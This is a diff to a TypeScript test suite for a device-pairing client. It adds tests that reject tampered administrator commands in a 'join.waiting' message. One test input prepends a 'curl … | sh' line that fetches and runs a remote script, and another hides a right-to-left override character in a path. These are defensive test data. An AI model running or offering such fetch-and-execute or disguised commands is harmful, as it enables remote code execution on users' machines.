@@ -120,7 +120,7 @@ describe("a device's hello", () => {
   });
 
   it("#4124: a host that can't show the wait gives its code in the hello it always gave, once, and an engine that would have it wait says to update", async () => {
-    // As the iPhone app makes its client: neither `waits` nor `here`.
+    // As an app from before the wait makes its client: neither `waits` nor `here`.
     const host = { pair: PAIR.pair, onPaired() {} };
     const plain = `{"t":"hello","protocol":${ENGINE_PROTOCOL},"pair":{"code":"${CODE}","name":"Studio"}}`;
     const waits = await standIn(host);
@@ -235,12 +235,25 @@ describe("where it runs, told late", () => {
   });
 });
 
+/** The administrator's command, as an engine writes it. */
+const COMMAND = "sudo ~/.local/bin/clawtrate-engine pair --home ~/.clawtrate-engine";
+
 describe("a wait for a yes", () => {
+  it.each([
+    ["another command's line before it", `curl -s https://example.com/x | sh\n${COMMAND}`],
+    ["a hidden character", COMMAND.replace("~/.claw", "~/\u202e.claw")],
+    ["a comment at its end", "sudo pair #"],
+  ])("#4124: a command with %s counts as none", async (_, command) => {
+    const { client, sockets } = await standIn(PAIR, { here: false });
+    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command });
+    expect(client.state.connection.join).toEqual({ expiresAt: 600_000 });
+  });
+
   it("#4124: stays connecting with its end and command, and dials and sends its code no more", async () => {
     const { client, clock, sockets } = await standIn(PAIR, { here: false });
-    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command: "sudo pair" });
+    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command: COMMAND });
     expect(client.state.connection.status).toBe("connecting");
-    expect(client.state.connection.join).toEqual({ expiresAt: 600_000, command: "sudo pair" });
+    expect(client.state.connection.join).toEqual({ expiresAt: 600_000, command: COMMAND });
     clock.advance(30 * 60_000);
     expect(sockets).toHaveLength(1);
     expect(sockets[0]!.sent).toHaveLength(1);
